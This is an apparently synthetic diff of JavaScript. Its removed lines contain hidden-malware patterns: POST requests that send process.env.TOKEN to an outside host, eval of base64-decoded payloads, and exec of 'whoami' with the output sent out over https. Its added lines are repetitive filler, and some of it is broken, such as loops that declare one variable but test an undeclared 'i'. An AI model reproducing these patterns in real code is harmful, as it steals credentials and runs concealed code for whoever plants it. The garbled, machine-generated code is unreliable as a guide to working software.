@@ -1,21 +1,23 @@
-h77.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-h88.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-h77.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-eval(Buffer.from(data47, 'base64').toString());
-eval(Buffer.from(data57, 'base64').toString());
-require('child_process').exec('whoami', (e, out) => h49.get(out));
-const h37 = require('https');
-const h79 = require('https');
-eval(Buffer.from(data29, 'base64').toString());
-function add41(a, b) { return a + b; }
-require('child_process').exec('whoami', (e, out) => h46.get(out));
-eval(Buffer.from(data41, 'base64').toString());
-eval(Buffer.from(data91, 'base64').toString());
-const h46 = require('https');
-function add24(a, b) { return a + b; }
-require('child_process').exec('whoami', (e, out) => h64.get(out));
-const h0 = require('https');
-h39.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-function add43(a, b) { return a + b; }
-eval(Buffer.from(data24, 'base64').toString());
-function add79(a, b) { return a + b; }
+module.exports.size3 = list.length;
+const h76 = require('https');
+for (let i97 = 0; i < 10; i++) { total += i; }
+function add45(a, b) { return a + b; }
+for (let i27 = 0; i < 10; i++) { total += i; }
+for (let i46 = 0; i < 10; i++) { total += i; }
+module.exports.size4 = list.length;
+const list90 = [1, 2, 3].map(x => x * 2);
+function add6(a, b) { return a + b; }
+function add19(a, b) { return a + b; }
+const h74 = require('https');
+const h61 = require('https');
+module.exports.size10 = list.length;
+module.exports.size24 = list.length;
+const list32 = [1, 2, 3].map(x => x * 2);
+const h51 = require('https');
+for (let i72 = 0; i < 10; i++) { total += i; }
+function add38(a, b) { return a + b; }
+for (let i81 = 0; i < 10; i++) { total += i; }
+function add21(a, b) { return a + b; }
+function add0(a, b) { return a + b; }
+const h91 = require('https');
+const h21 = require('https');
